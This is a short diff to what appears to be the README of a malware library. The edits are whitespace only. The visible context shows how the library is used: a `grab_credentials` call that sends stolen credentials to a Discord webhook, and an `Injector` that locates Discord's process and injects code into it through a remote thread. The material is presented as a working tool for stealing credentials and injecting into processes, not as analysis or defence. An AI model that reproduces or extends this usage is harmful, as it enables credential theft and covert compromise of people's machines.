@@ -102,6 +102,7 @@ code runs.
 ### Standalone mode (no injection, as before)
 ```python
 from malware import grab_credentials
+
 grab_credentials(webhook_url="https://discord.com/api/webhooks/...")
 ```
 
@@ -110,7 +111,7 @@ grab_credentials(webhook_url="https://discord.com/api/webhooks/...")
 from malware import Injector
 
 injector = Injector(target_name="discord.exe")
-pid = injector.find_target()            # finds Discord's PID
+pid = injector.find_target()  # finds Discord's PID
 thread = injector.inject_via_remote_thread()  # inject and run inside
 ```
 
